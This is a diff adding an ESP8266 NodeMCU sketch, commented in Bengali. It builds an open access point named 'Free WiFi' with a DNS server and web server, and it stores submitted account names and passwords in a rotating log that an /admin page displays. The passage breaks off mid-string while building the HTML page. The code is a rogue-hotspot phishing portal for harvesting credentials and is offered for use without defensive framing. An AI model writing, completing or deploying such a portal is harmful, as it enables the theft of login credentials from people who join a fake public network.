@@ -1,0 +1,67 @@
+// ফ্রি WiFi - NodeMCU ESP8266
+// বড় অ্যানিমেটেড বাংলা বার্তা + সর্বোচ্চ ৭টি লগ সংরক্ষণ (ল্যাগ/মেমরি চাপ কমাতে) + Admin ভিউ ও ডিলিট
+// অ্যাডমিন পেজ: http://192.168.4.1/admin
+
+#include <ESP8266WiFi.h>
+#include <DNSServer.h>
+#include <ESP8266WebServer.h>
+
+extern "C" {
+#include <user_interface.h>
+}
+
+const char* apSSID = "ফ্রি WiFi";
+
+IPAddress apIP(192, 168, 4, 1);
+IPAddress netMsk(255, 255, 255, 0);
+
+DNSServer dnsServer;
+ESP8266WebServer server(80);
+
+struct LoginEntry {
+  String method;
+  String account;
+  String password;
+};
+
+// সর্বোচ্চ ৭টি ডেটা রাখা হবে যাতে বোর্ডে বেশি লোড বা ল্যাগ না পড়ে
+const int MAX_LOGS = 7;
+LoginEntry logs[MAX_LOGS];
+int logCount = 0;
+
+String escapeHtml(String s) {
+  s.replace("&", "&amp;");
+  s.replace("<", "&lt;");
+  s.replace(">", "&gt;");
+  s.replace("\"", "&quot;");
+  s.replace("'", "&#39;");
+  return s;
+}
+
+void addLog(String method, String acc, String pass) {
+  if (logCount < MAX_LOGS) {
+    logs[logCount].method = method;
+    logs[logCount].account = acc;
+    logs[logCount].password = pass;
+    logCount++;
+  } else {
+    // সবচেয়ে পুরনো এন্ট্রিটি বাদ দিয়ে নতুনটি শেষে রাখা হচ্ছে
+    for (int i = 0; i < MAX_LOGS - 1; i++) {
+      logs[i] = logs[i + 1];
+    }
+    logs[MAX_LOGS - 1].method = method;
+    logs[MAX_LOGS - 1].account = acc;
+    logs[MAX_LOGS - 1].password = pass;
+  }
+}
+
+String pageHeader(String title, String bgStyle) {
+  String h = "<!DOCTYPE html><html><head>";
+  h += "<meta charset='UTF-8'>";
+  h += "<meta name='viewport' content='width=device-width, initial-scale=1'>";
+  h += "<title>" + title + "</title>";
+  h += "<style>";
+  h += "*{box-sizing:border-box}";
+  h += "body{margin:0;font-family:sans-serif;text-align:center;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:18px;" + bgStyle + "}";
+  h += "@keyframes bgmove{0%{background-position:0% 50%}50%{background-position:100% 50%}100%{background-position:0% 50%}}";
+  h += ".box{background:rgba(255,255,255,0.97);max-width:430px;width:100%;paddi
